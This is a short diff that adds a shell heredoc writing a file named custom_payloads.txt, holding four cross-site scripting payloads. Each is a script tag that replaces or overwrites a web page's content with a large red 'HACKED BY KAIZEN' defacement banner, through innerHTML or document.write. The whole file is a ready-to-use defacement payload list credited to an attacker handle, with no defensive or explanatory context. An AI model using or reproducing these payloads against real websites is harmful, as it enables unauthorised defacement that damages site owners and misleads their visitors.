@@ -1,0 +1,6 @@
+cat > custom_payloads.txt << 'EOF'
+<script>document.body.innerHTML='<h1 style="color:red;font-size:100px;text-align:center;margin-top:20%">HACKED BY KAIZEN</h1>'</script>
+<script>document.write('<h1 style="color:red;font-size:100px;text-align:center;margin-top:20%">HACKED BY KAIZEN</h1>')</script>
+<script>document.body.style.background='black';document.body.innerHTML='<h1 style="color:red;font-size:80px;text-align:center;margin-top:20%">🔥 HACKED BY KAIZEN 🔥</h1>'</script>
+<script>document.getElementById('content').innerHTML='<h1 style="color:red">HACKED BY KAIZEN</h1>'</script>
+EOF
